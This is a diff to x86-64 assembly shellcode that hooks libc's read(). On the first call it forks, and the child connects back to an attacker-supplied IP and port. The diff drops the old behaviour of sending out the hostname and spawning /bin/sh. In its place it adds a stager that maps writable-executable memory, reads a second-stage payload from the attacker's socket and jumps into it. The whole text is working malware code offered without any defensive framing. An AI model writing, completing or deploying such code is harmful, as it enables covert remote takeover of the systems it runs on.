@@ -13,7 +13,10 @@
  *   0x12345678  dword  -> attacker IPv4 in network byte order (as LE imm)
  *   0xA55A      word   -> attacker TCP port in network byte order
  *
- * Behaviour:
+ * Behaviour (child):
+ *   connect back, dup2 the socket onto 0/1/2, mmap RWX, read the stage-2
+ *   blob from the socket and jump to it.  The child never execs a libc
+ *   program, so the read() hook cannot re-trigger inside it (no fork chain).
  *   gate == 0  -> set gate, fork(); child connects back and execs /bin/sh;
  *                 parent restores registers and emulates the displaced
  *                 read() prologue, then jumps to read()+N.
@@ -92,23 +95,13 @@ child:
     mov rsi, rsp
     mov edx, 16
     syscall
+    add rsp, 16
     test eax, eax
     jnz exit_child
 
     /* alarm(0): cancel the connect timeout now that we are connected */
     mov eax, 37
     xor edi, edi
-    syscall
-
-    /* uname(buf); write(fd, nodename, 65) */
-    sub rsp, 400
-    mov eax, 63
-    mov rdi, rsp
-    syscall
-    mov eax, 1
-    mov edi, r12d
-    lea rsi, [rsp + 65]
-    mov edx, 65
     syscall
 
     /* dup2(fd, 0/1/2) */
@@ -132,17 +125,56 @@ child:
     xor edx, edx
     syscall
 
-    /* execve("/bin/sh", ["/bin/sh", NULL], NULL) */
-    xor edx, edx
-    push rdx
-    movabs rbx, 0x0068732f6e69622f
-    push rbx
-    mov rdi, rsp
-    push rdx
-    push rdi
-    mov rsi, rsp
-    mov eax, 59
+    /* mmap(NULL, 0x4000, RWX, PRIVATE|ANONYMOUS, -1, 0) */
+    xor edi, edi
+    mov esi, 0x4000
+    mov edx, 7
+    mov r10d, 0x22
+    or r8, -1
+    xor r9d, r9d
+    mov eax, 9
     syscall
+    test rax, rax
+    js exit_child
+    mov rbx, rax                /* base */
+
+    /* frame: <u32 len><blob>; read exactly len bytes */
+    sub rsp, 16
+    xor r12d, r12d              /* got */
+.len_loop:
+    lea rsi, [rsp + r12]
+    mov edx, 4
+    sub edx, r12d
+    xor eax, eax
+    xor edi, edi
+    syscall
+    test eax, eax
+    jle exit_child
+    add r12d, eax
+    cmp r12d, 4
+    jb .len_loop
+    mov r13d, dword ptr [rsp]   /* len */
+    cmp r13d, 0x4000
+    ja exit_child
+    xor r12d, r12d
+.blob_loop:
+    lea rsi, [rbx + r12]
+    mov edx, r13d
+    sub edx, r12d
+    xor eax, eax
+    xor edi, edi
+    syscall
+    test eax, eax
+    jle exit_child
+    add r12d, eax
+    cmp r12d, r13d
+    jb .blob_loop
+    add rsp, 16
+
+    /* hand control to the stage-2 blob; stack laid out as after a call */
+    and rsp, -16
+    sub rsp, 8
+    jmp rbx
 
 exit_child:
     mov eax, 231                /* exit_group(0) */
@@ -157,3 +189,4 @@ fast_path:
     .fill 33, 1, 0x90
     .byte 0xE9
     .long 0xD1E2F3A4
+
